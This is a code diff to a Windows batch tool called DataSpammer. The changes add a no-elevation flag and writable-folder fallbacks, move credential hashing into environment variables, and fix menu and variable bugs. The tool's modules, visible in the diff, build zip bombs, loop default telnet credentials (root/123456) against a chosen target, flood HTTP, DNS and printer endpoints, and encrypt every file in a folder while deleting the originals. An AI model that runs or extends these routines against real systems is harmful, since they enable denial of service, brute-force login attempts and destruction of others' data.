@@ -98,7 +98,6 @@
 ::      More Workflow Tests and Improve Argument Parsing 
 
 ::      Implement Privilege Check
-::      Add exe Files to Compiled Version
 ::      Replace some Advanced settings with direct console access
 ::      Rework Dev Options
 ::      Config Validation before Write
@@ -347,6 +346,14 @@
             set "u_flag=/unsecure "
             call :color _Green "Unsecure Mode is enabled" warning
         )
+        if /I "%%~A"=="noelev" (
+            set "noelev=1"
+            call :color _Yellow "No-Elevation Mode is enabled" warning
+        )
+        if /I "%%~A"=="/noelev" (
+            set "noelev=1"
+            call :color _Yellow "No-Elevation Mode is enabled" warning
+        )
     )
     
     :: Check occurs also after :parse.settings
@@ -358,7 +365,7 @@
 
     :: Check for Line Issues
     if not "%is_compiled%"=="1" (
-        findstr /v "$" "%~nx0" >nul
+        findstr /v "$" "%~f0" >nul
         if errorlevel 1 (
             call :color _Green "Line endings are correct." okay
         ) else (
@@ -382,7 +389,7 @@
     )
 
     :: Regular Argument Checks - Documented at help.startup
-    if "%~1"=="faststart" title DataSpammer && goto sys_enable_ascii_tweak
+    if "%~1"=="faststart" title DataSpammer && goto faststart_entry
     if "%~1"=="update" title DataSpammer && goto fast_git_update
     if "%~1"=="update.script" title DataSpammer && call :update_script "%~2" && goto cancel
     if "%~1"=="remove" title DataSpammer && goto sys_delete_script
@@ -444,10 +451,7 @@
     if defined logging if not "%logging%"=="0" (
         set "logfile=DataSpammer.log"
         set "folder=%USERPROFILE%\Documents\DataSpammerLog"
-
-        if not exist "!folder!" (
-            mkdir "!folder!" >nul 2>&1
-        )
+        call :ensure_writable "!folder!" dir folder "%LOCALAPPDATA%\DataSpammer\Logs"
     )
 
     if "%chcp%"=="65001" (
@@ -473,33 +477,37 @@
     if defined color ( color %color% >nul ) else ( color 0F >nul )
 
     :: Elevate Script with sudo, gsudo or powershell
-    net session >nul 2>&1
-    if %errorLevel% neq 0 (
-        if "%elevation%"=="sudo" (
-            for /f "delims=" %%A in ('where sudo 2^>nul') do set SUDO_PATH=%%A
-            %SUDO_PATH% --new-window -- "%elevPath%" %cmdPath% /c ""%~f0" %b_flag%%v_flag%%u_flag%" || goto elevation_failed
-            goto cancel
+    if "%noelev%"=="1" (
+        call :color _Yellow "Elevation skipped via noelev parameter." warning
+    ) else (
+        net session >nul 2>&1
+        if %errorLevel% neq 0 (
+            if "%elevation%"=="sudo" (
+                for /f "delims=" %%A in ('where sudo 2^>nul') do set SUDO_PATH=%%A
+                %SUDO_PATH% --new-window -- "%elevPath%" %cmdPath% /c ""%~f0" %b_flag%%v_flag%%u_flag%" || goto elevation_failed
+                goto cancel
+            )
+            if "%elevation%"=="gsudo" (
+                for /f "delims=" %%A in ('where gsudo 2^>nul') do set GSUDO_PATH=%%A
+                %GSUDO_PATH% --new "%elevPath%" %cmdPath% /c ""%~f0" %b_flag%%v_flag%%u_flag%" || goto elevation_failed
+                goto cancel
+            )
+            if "%elevation%"=="pwsh" (
+                %powershell_short% -Command "Start-Process '%elevPath%' -ArgumentList 'cmd.exe','/c',\"`\"%~f0`\" %b_flag%%v_flag%%u_flag%\" -Verb RunAs" || goto elevation_failed
+                goto cancel
+            )
+            if "%elevation%"=="off" (
+                call :color _Green "Elevation is disabled." okay
+            ) else (
+                %errormsg%
+                call :color _Red "Error while trying to elevate script." error
+                call :color _Yellow "Please run the script manually as Administrator." warning
+                pause
+                goto cancel
+            )
         )
-        if "%elevation%"=="gsudo" (
-            for /f "delims=" %%A in ('where gsudo 2^>nul') do set GSUDO_PATH=%%A
-            %GSUDO_PATH% --new "%elevPath%" %cmdPath% /c ""%~f0" %b_flag%%v_flag%%u_flag%" || goto elevation_failed
-            goto cancel
-        )
-        if "%elevation%"=="pwsh" (
-            %powershell_short% -Command "Start-Process '%elevPath%' -ArgumentList 'cmd.exe','/c',\"`\"%~f0`\" %b_flag%%v_flag%%u_flag%\" -Verb RunAs" || goto elevation_failed
-            goto cancel
-        )
-        if "%elevation%"=="off" (
-            call :color _Green "Elevation is disabled." okay
-        ) else (
-            %errormsg%
-            call :color _Red "Error while trying to elevate script." error
-            call :color _Yellow "Please run the script manually as Administrator." warning
-            pause
-            goto cancel
-        )
+        call :color _Green "Elevation successful." okay
     )
-    call :color _Green "Elevation successful." okay
 
     if "%monitoring%"=="1" (
         call :color _Green "Monitoring Socket is enabled." warning
@@ -518,8 +526,9 @@
         call :log Running_on_64-Bit_Windows INFO
     )
 
-    :: Check if Temp Folder is writable
-    call :rw_check "%temp%"
+    :: Check if Temp Folder is writable (auto-fix or fallback to LocalAppData)
+    set "work_temp=%temp%"
+    call :ensure_writable "%work_temp%" dir work_temp "%LOCALAPPDATA%\DataSpammer\Temp"
     if "%errorlevel%"=="1" (
         %errormsg%
         call :color _Red "Temp Folder is not writable." error
@@ -527,12 +536,13 @@
         call :log Temp_Folder_Not_Writable WARN
         call :sys_lt 10 count
     ) else (
-        call :color _Green "Temp Folder is writable." okay
+        call :color _Green "Temp Folder is writable: !work_temp!" okay
         call :log Temp_Folder_Is_Writable INFO
     )
 
-    :: Check if local dir is writable
-    call :rw_check "%exec-dir%"
+    :: Check if local dir is writable (auto-fix permissions or fallback)
+    set "lock_dir=%~dp0"
+    call :ensure_writable "%exec-dir%" dir lock_dir "%LOCALAPPDATA%\DataSpammer"
     if "%errorlevel%"=="1" (
         %errormsg%
         call :color _Red "Local Directory is not writable." error
@@ -540,7 +550,7 @@
         call :sys_lt 10 count
         call :log Local_Directory_Is_Not_Writable ERROR
     ) else (
-        call :color _Green "Local Directory is writable." okay
+        call :color _Green "Local Directory / Fallback is writable: !lock_dir!" okay
         call :log Local_Directory_Is_Writable INFO
     )
 
@@ -557,15 +567,16 @@
         call :log Registry_Is_Writable INFO
     )
 
-    call :rw_check "%userprofile%\Documents\DataSpammerLog"
+    if not defined folder set "folder=%USERPROFILE%\Documents\DataSpammerLog"
+    call :ensure_writable "!folder!" dir folder "%LOCALAPPDATA%\DataSpammer\Logs"
     if "%errorlevel%"=="1" (
         %errormsg%
-        call :color _Red "Documents Folder is not writable." error
+        call :color _Red "Log Folder is not writable." error
         call :color _Yellow "Logs may not be saved." warning
         call :log Logging_Folder_Is_Not_Writable ERROR
         call :sys_lt 10 count
     ) else (
-        call :color _Green "Documents Folder is writable." okay
+        call :color _Green "Log Folder is writable: !folder!" okay
         call :log Logging_Folder_Is_Writable INFO
     )
 
@@ -600,9 +611,11 @@
     call :log ------------------- INFO
     call :log . INFO
 
+    if not defined lock_dir set "lock_dir=%~dp0"
+    if not "%lock_dir:~-1%"=="\" set "lock_dir=%lock_dir%\"
     :: If lockfile exists, extract PID 
-    if exist "%~dp0dataspammer.lock" (
-        for /f "usebackq delims=" %%L in ("%~dp0dataspammer.lock") do set "pidlock=%%L"
+    if exist "%lock_dir%dataspammer.lock" (
+        for /f "usebackq delims=" %%L in ("%lock_dir%dataspammer.lock") do set "pidlock=%%L"
     ) else (
         call :log No_Lock_Exists INFO
         goto lock_create
@@ -641,19 +654,21 @@
             call :color _Red "DataSpammer may have crashed or was closed. Deleting lock file..." error
             call :color _Red "Be aware that some tasks may not have finished properly." error
             if !logging! == 1 call :log DataSpammer_may_have_crashed ERROR
-            del "%~dp0dataspammer.lock" >%destination21%
+            del "%lock_dir%dataspammer.lock" >%destination21%
             timeout /t 5 /nobreak >nul
         )
     ) else (
         :: No PID found in lock file. Delete it 
         call :color _Yellow "No PID Found - Deleting Lock..." warning
         call :log PID_Empty ERROR
-        del "%~dp0dataspammer.lock" >nul
+        del "%lock_dir%dataspammer.lock" >nul
     )
 
     :lock_create
     :: Create a new lock & write current PID to it
-    > "%~dp0dataspammer.lock" echo %PID%
+    call :ensure_writable "%lock_dir%" dir lock_dir "%LOCALAPPDATA%\DataSpammer"
+    if not "%lock_dir:~-1%"=="\" set "lock_dir=%lock_dir%\"
+    > "%lock_dir%dataspammer.lock" echo %PID%
     if "%errorlevel%"=="1" ( %errormsg% && call :color _Red "Failed to create lock file." error && call :sys_lt 6 count )
 
     :: Change to WT
@@ -677,9 +692,13 @@
 
     for /f "delims=" %%a in ('%powershell_short% -Command "$pass = Read-Host 'Please enter your Password' -AsSecureString; [Runtime.InteropServices.Marshal]::PtrToStringAuto([Runtime.InteropServices.Marshal]::SecureStringToBSTR($pass))"') do set "password=%%a"
     
-    :: Calculate SHA256 Hashes
-    for /f "delims=" %%a in ('%powershell_short% -command "$h = [BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash([System.Text.Encoding]::UTF8.GetBytes('%password%'))) -replace '-'; $h.ToLower()"') do set "password_hash=%%a"
-    for /f "delims=" %%a in ('%powershell_short% -command "$h = [BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash([System.Text.Encoding]::UTF8.GetBytes('%username_script%'))) -replace '-'; $h.ToLower()"') do set "username_hash=%%a"
+    :: Calculate SHA256 Hashes safely via environment variables
+    set "_DS_PASS=!password!"
+    set "_DS_USER=!username_script!"
+    for /f "delims=" %%a in ('%powershell_short% -command "$h = [BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash([System.Text.Encoding]::UTF8.GetBytes($env:_DS_PASS))) -replace '-'; $h.ToLower()"') do set "password_hash=%%a"
+    for /f "delims=" %%a in ('%powershell_short% -command "$h = [BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash([System.Text.Encoding]::UTF8.GetBytes($env:_DS_USER))) -replace '-'; $h.ToLower()"') do set "username_hash=%%a"
+    set "_DS_PASS="
+    set "_DS_USER="
 
     :: Extract Stored Username and Password
     call :color _Green "Extracting Hash from Registry..." pending
@@ -743,17 +762,27 @@
     :: Curl GitHub API, extract latest version & compare with current script version
     call :log Curling_Github_API INFO
     call :color _Green "Checking for Updates..." pending
-    curl -s %api_url% > apianswer.txt
+    set "latest_version="
+    set "api_tmp=%temp%\ds_apianswer.txt"
+    curl -s %api_url% > "%api_tmp%"
     call :sys_lt 2
     :: Extract Tag Name from JSON Response
-    for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" apianswer.txt') do (
-        set "latest_version=%%a"
+    if exist "%api_tmp%" (
+        for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" "%api_tmp%"') do (
+            set "latest_version=%%a"
+        )
+        del "%api_tmp%" >nul 2>&1
+    )
+    if not defined latest_version (
+        call :color _Yellow "Could not check for updates (offline or API limit)." warning
+        call :log Update_Check_Failed_Or_Empty WARN
+        set "uptodate=up"
+        exit /b 0
     )
     :: Compare latest version with current script version
     set "latest_version=%latest_version:"=%"
     if "%latest_version%" equ "%current_script_version%" ( set "uptodate=up" ) else ( set "uptodate=%current_script_version%" )
     call :log "Latest_Version:_%latest_version%_Current_Version:_%current_script_version%" INFO
-    del apianswer.txt
     exit /b
     
 :git_version_clean
@@ -1071,6 +1100,7 @@
     pause
     call :log Benchmark_Results_Command_"%command%"_Total_!total!ms_Average_!average!ms INFO
     call :clean_variables average total iterations command
+    endlocal
     goto advanced_options
 
 
@@ -1363,12 +1393,16 @@
 
     for /f "delims=" %%a in ('%powershell_short% -Command "$pass = Read-Host 'Please enter your Password' -AsSecureString; [Runtime.InteropServices.Marshal]::PtrToStringAuto([Runtime.InteropServices.Marshal]::SecureStringToBSTR($pass))"') do set "password=%%a"
 
-    call :color _Bluee "Hashing the Username and Password..." pending
-    set "pscmd= $input = '%username_script%'; $bytes = [System.Text.Encoding]::UTF8.GetBytes($input); $sha = [System.Security.Cryptography.SHA256]::Create(); $hash = $sha.ComputeHash($bytes); ($hash | ForEach-Object { $_.ToString('x2') }) -join ''"
+    call :color _Blue "Hashing the Username and Password..." pending
+    set "_DS_USER=!username_script!"
+    set "_DS_PASS=!password!"
+    set "pscmd=$bytes = [System.Text.Encoding]::UTF8.GetBytes($env:_DS_USER); $sha = [System.Security.Cryptography.SHA256]::Create(); $hash = $sha.ComputeHash($bytes); ($hash | ForEach-Object { $_.ToString('x2') }) -join ''"
     for /f "usebackq delims=" %%a in (`%powershell_short% -Command "%pscmd%"`) do set "username_hash=%%a"
 
-    set "pscmd= $input = '%password%'; $bytes = [System.Text.Encoding]::UTF8.GetBytes($input); $sha = [System.Security.Cryptography.SHA256]::Create(); $hash = $sha.ComputeHash($bytes); ($hash | ForEach-Object { $_.ToString('x2') }) -join ''"
+    set "pscmd=$bytes = [System.Text.Encoding]::UTF8.GetBytes($env:_DS_PASS); $sha = [System.Security.Cryptography.SHA256]::Create(); $hash = $sha.ComputeHash($bytes); ($hash | ForEach-Object { $_.ToString('x2') }) -join ''"
     for /f "usebackq delims=" %%a in (`%powershell_short% -Command "%pscmd%"`) do set "password_hash=%%a"
+    set "_DS_USER="
+    set "_DS_PASS="
 
     :: Save the hashed values in a secure location>%destination%
     echo UsernameHash: %username_hash% >%destination%
@@ -1395,7 +1429,14 @@
     call :log Encrypting_Script WARN
     call :color _Blue "Encrypting..." pending
     call :sys_lt 1
-    cd /d "%~dp0 "
+    cd /d "%~dp0"
+    call :ensure_writable "%~dp0" dir
+    if errorlevel 1 (
+        %errormsg%
+        call :color _Red "Script directory is not writable. Cannot encrypt." error
+        pause
+        goto advanced_options
+    )
     :: Version Update checks for this File
     reg add "HKCU\Software\DataSpammer" /v Token /t REG_SZ /d "%reg_hash%%random%" /f
     call :reg_hash_check_clear
@@ -1442,8 +1483,8 @@
     echo: 
     choice /C 1234S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
-        if %_erl%==1 goto (
-            call :log Chaning_Elevation_to_pwsh WARN
+        if %_erl%==1 (
+            call :log Changing_Elevation_to_pwsh WARN
             call :update_config "elevation" "" "pwsh"
             call :color _Green "Switched to Powershell Elevation." okay
             call :sys_lt 2
@@ -1507,32 +1548,32 @@
     call :sys_lt 1
     echo: 
     call :sys_lt 1
-    echo [3] Switch Elevation Method (pswh / sudo / gsudo)
+    echo [2] Switch Elevation Method (pwsh / sudo / gsudo)
     call :sys_lt 1
     echo: 
     call :sys_lt 1
-    echo [4] Logging
+    echo [3] Logging
     call :sys_lt 1
     echo: 
     call :sys_lt 1
-    echo [5] Change Color
+    echo [4] Change Color
     call :sys_lt 1
     echo: 
     call :sys_lt 1
-    echo [6] Change Codepage ( Emoji Support^! ) 
+    echo [5] Change Codepage ( Emoji Support^! ) 
     call :sys_lt 1
     echo: 
     call :sys_lt 1
-    echo [7] Go back
+    echo [6] Go back
     choice /C 123456S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
         if %_erl%==1 (
-            call :log Chaning_Default_Filename WARN
-            :df.filename.input
+            call :log Changing_Default_Filename WARN
+            :df_filename_input
             set /p default-filename=Type in the Filename you want to use:
-            call :fd_check file %default-filename%
-            if "%errorlevel%"=="1" goto df_filename_input
-            call :update_config "default-filename" "" "%default-filename%" 
+            call :fd_check file "!default-filename!"
+            if "!errorlevel!"=="1" goto df_filename_input
+            call :update_config "default-filename" "" "!default-filename!" 
             goto restart_script
         )
         if %_erl%==2 goto switch_elevation
@@ -1548,9 +1589,13 @@
     %cls.debug%
     call :log Opened_Logging_Settings INFO
     %cls.debug%
-    if %logging% == 0 set "settings.logging=Disabled"
-     set "settings.logging=Enabled"
-    if %logging% == 2 set "settings.logging=Enabled (Only Critical)"
+    if "%logging%"=="0" (
+        set "settings.logging=Disabled"
+    ) else if "%logging%"=="2" (
+        set "settings.logging=Enabled (Only Critical)"
+    ) else (
+        set "settings.logging=Enabled"
+    )
     echo Logging is currently: %settings.logging%
     echo:
     call :sys_lt 1
@@ -1577,25 +1622,25 @@
     choice /C 12345S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
         if %_erl%==1 (
-             ( goto settings_logging )
             echo Do you want to set Logging to Only ERRORs / WARNs or General?
             choice /C CG /M "(C)ritical / (G)eneral"
-                if %_erl%==1 call :update_config "logging" "" "2"
-                if %_erl%==2 call :update_config "logging" "" "1"
+                set _erl=!errorlevel!
+                if !_erl!==1 call :update_config "logging" "" "2"
+                if !_erl!==2 call :update_config "logging" "" "1"
             call :color _Green "Logging Enabled." okay
             call :sys_lt 2
             goto restart_script
         )
         if %_erl%==2 (
-            if %logging% == 0 ( goto settings_logging )
+            if "%logging%"=="0" ( goto settings_logging )
             call :log Disabling_Logging WARN
             call :update_config "logging" "" "0"
             call :color _Green "Logging Disabled." okay
             call :sys_lt 2
             goto restart_script
         )
-        if %_erl%==3 %cls.debug% && call :color _Blue "Opening Log..." pending & notepad %userprofile%\Documents\DataSpammerLog\DataSpammer.log && pause && goto settings_logging
-        if %_erl%==4 %cls.debug% && %erase_short% %userprofile%\Documents\DataSpammerLog\DataSpammer.log && call :color _Yellow "Cleared Log." warning && pause && goto settings_logging
+        if %_erl%==3 %cls.debug% && call :color _Blue "Opening Log..." pending & if exist "!folder!\!logfile!" ( notepad "!folder!\!logfile!" ) else ( call :color _Yellow "Log file does not exist yet." warning ) & pause && goto settings_logging
+        if %_erl%==4 %cls.debug% && if exist "!folder!\!logfile!" ( %erase_short% "!folder!\!logfile!" ) && call :color _Yellow "Cleared Log." warning && pause && goto settings_logging
         if %_erl%==5 goto settings
         if %_erl%==6 call :standby
     goto settings_logging
@@ -1612,22 +1657,26 @@
     call :color _Green "[1] Setup"
     echo:
     call :sys_lt 1
-    call :color _Blue"[2] Back"
+    call :color _Red "[2] Remove"
+    echo:
+    call :sys_lt 1
+    call :color _Blue "[3] Back"
     echo:
 
-    choice /C 12S /T 120 /D S  /M "Choose an Option from Above:"
+    choice /C 123S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
         if %_erl%==1 (
             %cls.debug%
+            call :ensure_writable "%USERPROFILE%\Desktop" dir
             set "targetShortcut=%USERPROFILE%\Desktop\DataSpammer.lnk"
-            set "targetPath=%~0"
+            set "targetPath=%~f0"
             %powershell_short% -Command "$WshShell = New-Object -ComObject WScript.Shell; $Shortcut = $WshShell.CreateShortcut('%targetShortcut%'); $Shortcut.TargetPath = '%targetPath%'; $Shortcut.Save()"
             call :color _Green "Desktop Icon Created Successfully." okay
             goto menu
         )
         if %_erl%==2 (
             %cls.debug%
-            %erase_short% "%USERPROFILE%\Desktop\DataSpammer.lnk" >nul
+            if exist "%USERPROFILE%\Desktop\DataSpammer.lnk" %erase_short% "%USERPROFILE%\Desktop\DataSpammer.lnk" >nul
             call :color _Yellow "Desktop Icon Removed Successfully." warning
             goto settings
         )
@@ -1649,10 +1698,11 @@
     call :log Opened_Start INFO
     %cls.debug%
 
+    set "where_output="
     for /f "delims=" %%a in ('where python 2^>nul') do (
         set "where_output=%%a"
     )
-    if not defined where_output (set "python.line=echo:") else ( set "python.line=[4] Python Scripts (Experimental)" ) 
+    if not defined where_output (set "python.line=") else ( set "python.line=[4] Python Scripts (Experimental)" ) 
 
 
 :start_verified
@@ -1674,15 +1724,25 @@
     call :sys_lt 1
     call :color _White "[3] Go back"
     call :sys_lt 1
-    echo %python.line%
-    call :sys_lt 1
-    choice /C 1234S /T 120 /D S  /M "Choose an Option from Above:"
-        set _erl=%errorlevel%
-        if %_erl%==1 goto local_spams
-        if %_erl%==2 goto internet_spams
-        if %_erl%==3 goto menu
-        if %_erl%==4 goto python_spams    
-        if %_erl%==4 call :standby
+    if defined python.line (
+        echo %python.line%
+        call :sys_lt 1
+        choice /C 1234S /T 120 /D S  /M "Choose an Option from Above:"
+            set _erl=%errorlevel%
+            if !_erl!==1 goto local_spams
+            if !_erl!==2 goto internet_spams
+            if !_erl!==3 goto menu
+            if !_erl!==4 goto python_spams
+            if !_erl!==5 call :standby
+    ) else (
+        echo:
+        choice /C 123S /T 120 /D S  /M "Choose an Option from Above:"
+            set _erl=%errorlevel%
+            if !_erl!==1 goto local_spams
+            if !_erl!==2 goto internet_spams
+            if !_erl!==3 goto menu
+            if !_erl!==4 call :standby
+    )
     goto start_verified
 
 
@@ -1764,7 +1824,9 @@
 
 
 :python_zip_bomb
-    cd "%~dp0"
+    set "zip_dir=%~dp0"
+    call :ensure_writable "%zip_dir%" dir zip_dir "%LOCALAPPDATA%\DataSpammer"
+    cd /d "!zip_dir!"
 
     :python_zip_bomb_sub
     call :filename_check zipname "Filename (with .zip): "
@@ -1779,10 +1841,11 @@
         echo with zipfile.ZipFile(filename, "w", compression=zipfile.ZIP_DEFLATED^) as zipf:
         echo ^    for i in range(%COUNT%):
         echo ^        zipf.writestr(f"data_%%03d.bin" %% i, nullbytes)
-    ) > "%~dp0\zip.py"
+    ) > "!zip_dir!\zip.py"
 
-    python "%~dp0\zip.py"
-    %erase_short% "%~dp0\zip.py"
+    python "!zip_dir!\zip.py"
+    %erase_short% "!zip_dir!\zip.py" >nul 2>&1
+    call :done "Created ZIP bomb %zipname% in !zip_dir!"
 
 
 
@@ -1805,18 +1868,24 @@
 
 :telnet_spam
     %cls.debug%
-    echo root > temp.txt
-    echo 123456 >> temp.txt
-    echo exit >> temp.txt
+    call :verify_command "Telnet Spam" "telnet"
+    if "%errorlevel%"=="1" ( goto internet_spams )
+
+    call :ensure_writable "%temp%" dir
+    (
+        echo root
+        echo 123456
+        echo exit
+    ) > "%temp%\telnet_input.txt"
 
     set /P telnet.target=Enter the Target:
     set /P telnet.count=How many Requests should be made?: 
 
     for /L %%i in (1,1,%telnet.count%) do (
-        telnet %telnet.target% 23 < input.txt
+        telnet %telnet.target% 23 < "%temp%\telnet_input.txt"
     )
     
-    del temp.txt
+    del "%temp%\telnet_input.txt" >nul 2>&1
     call :log Finished_Telnet_Spam_on_%telnet.target% INFO
     call :done "The Script Tested the Telnet Server %telnet.target% with %telnet.count% Requests"
 
@@ -1920,9 +1989,6 @@
         set _erl=%errorlevel%
         if %_erl%==1 set "crypt_method=aes-256-cbc"
         if %_erl%==2 set "crypt_method=chacha20"
-    set /p encrypt-key=Enter the Encryption Key:
-    set /p encrypt-key-2=Repeat the Encryption Key:
-
 
 :encrypt_spam_folder_passwd
     %cls.debug%
@@ -1934,18 +2000,19 @@
     call :color _Blue "Encrypting files in ""%encrypt-dir%""..." pending
     for %%f in ("%encrypt-dir%\*") do (
         if /I not "%%~xf"==".enc" (
+            call :ensure_writable "%%f" file
             call :color _Blue "Encrypting file: """%%f"""" pending
-            if "%crypt.method%"=="aes-256-cbc" (
+            if "%crypt_method%"=="aes-256-cbc" (
                 openssl enc -aes-256-cbc -salt -in "%%f" -out "%%f.enc" -pass pass:%encrypt-key% -iter 100000
             ) else (
                 openssl enc -chacha20 -salt -in "%%f" -out "%%f.enc" -pass pass:%encrypt-key% -iter 100000
             )
-            erase "%%f" >%destination21%
+            if not errorlevel 1 erase "%%f" >%destination21%
             call :color _Green "File ""%%f"" encrypted to ""%%f.enc""." okay
         )
     )
     
-    call :color _Green "All files in %encrypt-dir% encrypted with %crypt.method%." okay
+    call :color _Green "All files in %encrypt-dir% encrypted with %crypt_method%." okay
     
     call :color _Yellow "Waiting 2 Seconds..." pending
     call :sys_lt 4
@@ -1953,14 +2020,15 @@
 
 
 
-:encrypt_spam__file
+:encrypt_spam_file
     %cls.debug%
-    set /p encrypt-dir=Enter the File Directory:
+    set /p encrypt-dir=Enter the File Path:
+    call :ensure_writable "%encrypt-dir%" file
     call :color _Blue "Enter the Encryption Method"
     choice /C AC /M "(A)ES or (C)hacha):"
         set _erl=%errorlevel%
-        if %_erl%==1 set "crypt.method=aes-256-cbc"
-        if %_erl%==2 set "crypt.method=chacha20"
+        if %_erl%==1 set "crypt_method=aes-256-cbc"
+        if %_erl%==2 set "crypt_method=chacha20"
 
 
 :encrypt_spam_file_passwd
@@ -1971,14 +2039,14 @@
 
     call :color _Blue "Encrypting file: ""%encrypt-dir%""" pending
 
-    if "%crypt.method%"=="aes-256-cbc" (
-        openssl enc -aes-256-cbc -salt -in "%encrypt-dir%" -out "%encrypt-dir%.enc" -pass pass:%encrypt-key%  -iter 100000
+    if "%crypt_method%"=="aes-256-cbc" (
+        openssl enc -aes-256-cbc -salt -in "%encrypt-dir%" -out "%encrypt-dir%.enc" -pass pass:%encrypt-key% -iter 100000
     ) else (
         openssl enc -chacha20 -salt -in "%encrypt-dir%" -out "%encrypt-dir%.enc" -pass pass:%encrypt-key% -iter 100000
     )
-    erase "%encrypt-dir%" >%destination21%
+    if not errorlevel 1 erase "%encrypt-dir%" >%destination21%
     call :color _Green "File ""%encrypt-dir%"" encrypted to ""%encrypt-dir%.enc""." okay
-    call :color _Blue "Encrypted with %crypt.method%"
+    call :color _Blue "Encrypted with %crypt_method%"
     call :color _Yellow "Waiting 10 Seconds..." pending
     timeout /t 10 /nobreak >nul
     goto menu
@@ -1991,23 +2059,23 @@
     call :color _Blue "Enter the Encryption Method"
     choice /C AC /M "(A)ES or (C)hacha):"
         set _erl=%errorlevel%
-        if %_erl%==1 set "crypt.method=aes-256-cbc"
-        if %_erl%==2 set "crypt.method=chacha20"
+        if %_erl%==1 set "crypt_method=aes-256-cbc"
+        if %_erl%==2 set "crypt_method=chacha20"
 
     call :color _Blue "Decrypting files in ""%encrypt-dir%""..."
     for %%f in ("%encrypt-dir%\*.enc") do (
         call :color _Blue "Decrypting file: ""%%f""" pending
 
-        if "%crypt.method%"=="aes-256-cbc" (
-            openssl enc -d -aes-256-cbc -salt -in "%%f" -out "%%f.dec" -pass pass:%encrypt-key% -iter 100000
+        if "%crypt_method%"=="aes-256-cbc" (
+            openssl enc -d -aes-256-cbc -salt -in "%%f" -out "%%f.dec" -pass pass:%decrypt-key% -iter 100000
         ) else (
-            openssl enc -d -chacha20 -in "%%f" -out "%%f.dec" -pass pass:%encrypt-key% -iter 100000
+            openssl enc -d -chacha20 -in "%%f" -out "%%f.dec" -pass pass:%decrypt-key% -iter 100000
         )
 
         call :color _Green "File ""%%f"" decrypted to ""%%f.dec""." okay
     )
 
-    call :color _Green "All files in %encrypt-dir% decrypted with %crypt.method%." okay
+    call :color _Green "All files in %encrypt-dir% decrypted with %crypt_method%." okay
 
     call :color _Yellow "Waiting 3 Seconds..." pending
     call :sys_lt 6
@@ -2017,23 +2085,24 @@
 
 :decrypt_spam_file    
     %cls.debug%
-    set /p decrypt-dir=Enter the File Directory:
+    set /p decrypt-dir=Enter the File Path:
+    call :ensure_writable "%decrypt-dir%" file
     set /p decrypt-key=Enter the Encryption Key:
     call :color _Blue "Enter the Encryption Method"
     choice /C AC /M "(A)ES or (C)hacha):"
         set _erl=%errorlevel%
-        if %_erl%==1 set "crypt.method=aes-256-cbc"
-        if %_erl%==2 set "crypt.method=chacha20"
+        if %_erl%==1 set "crypt_method=aes-256-cbc"
+        if %_erl%==2 set "crypt_method=chacha20"
 
-    call :color _Blue "Decrypting file: ""%encrypt-dir%""" pending
+    call :color _Blue "Decrypting file: ""%decrypt-dir%""" pending
 
-    if "%crypt.method%"=="aes-256-cbc" (
-        openssl enc -d -aes-256-cbc -salt -in "%encrypt-dir%" -out "%encrypt-dir%.dec" -pass pass:%encrypt-key% -iter 100000
+    if "%crypt_method%"=="aes-256-cbc" (
+        openssl enc -d -aes-256-cbc -salt -in "%decrypt-dir%" -out "%decrypt-dir%.dec" -pass pass:%decrypt-key% -iter 100000
     ) else (
-        openssl enc -d -chacha20 -in "%encrypt-dir%" -out "%encrypt-dir%.dec" -pass pass:%encrypt-key% -iter 100000
+        openssl enc -d -chacha20 -in "%decrypt-dir%" -out "%decrypt-dir%.dec" -pass pass:%decrypt-key% -iter 100000
     )
 
-    call :color _Green "File ""%encrypt-dir%"" decrypted to ""%encrypt-dir%.dec""." okay
+    call :color _Green "File ""%decrypt-dir%"" decrypted to ""%decrypt-dir%.dec""." okay
     call :color _Yellow "Waiting 3 Seconds..." pending
     call :sys_lt 6
     goto menu
@@ -2059,16 +2128,17 @@
     set /P printer-device=Choose a Device (full name):
 
     set /P printer.content=Enter the Content:
-    cd /d "%~dp0"
-    >> "%~dp0\%print.filename%.txt" echo %printer.content%
+    set "print_dir=%~dp0"
+    call :ensure_writable "%print_dir%" dir print_dir "%temp%"
+    cd /d "!print_dir!"
+    >> "!print_dir!\%print.filename%.txt" echo %printer.content%
 
     for /L %%i in (1,1,%printer.count%) do (
-        print %print.filename%.txt
-        print /D:"%printer-device%" %print.filename%.txt
+        print /D:"%printer-device%" "%print.filename%.txt"
     )
-    call :log Finished_Printer_Spam:%printer.count%_Requests_on_default_Printer INFO
-    %erase_short% %print.filename%.txt
-    call :done "The Script made %printer.count% Print-Jobs to Default Printer"
+    call :log Finished_Printer_Spam:%printer.count%_Requests_on_%printer-device% INFO
+    %erase_short% "%print.filename%.txt" >nul 2>&1
+    call :done "The Script made %printer.count% Print-Jobs to %printer-device%"
 
 
 
@@ -2087,6 +2157,7 @@
         curl -s -o NUL -w "Status: %{http_code}\n" !url!
     )
 
+    endlocal & set "requests=%requests%" & set "url=%url%"
     call :log Finished_HTTPS_Spam:%requests%_Requests_on_%url% INFO
     call :done "The Script Created %requests% Requests to %url%"
 
@@ -2101,7 +2172,7 @@
     set /P domain=Enter the Domain:
     set /P request_count=Enter the Request Count?:
 
-    if not defined domain_server set "domain_server= "
+    if not defined domain_server set "domain_server="
     %cls.debug%
     call :color _Blue "Now enter the Record type. A for IPv4 and AAAA for IPv6. Use A if unsure."
     set /P record_type=Enter the DNS Record Type (A or AAAA):
@@ -2116,6 +2187,7 @@
     )
     
     %cls.debug%
+    endlocal & set "request_count=%request_count%" & set "domain=%domain%" & set "domain_server=%domain_server%"
     call :log Finished_DNS_Spam:%request_count%_Requests_on_%domain_server% INFO
     call :done "The Script Created %request_count% for %domain% on %domain_server%"
 
@@ -2134,48 +2206,44 @@
     set /P content=Enter the File Content:
     set /P filecount=How many Files should be created:
     
-    echo %content% > %filename%.txt
-    
+    set "ftp_work=%temp%"
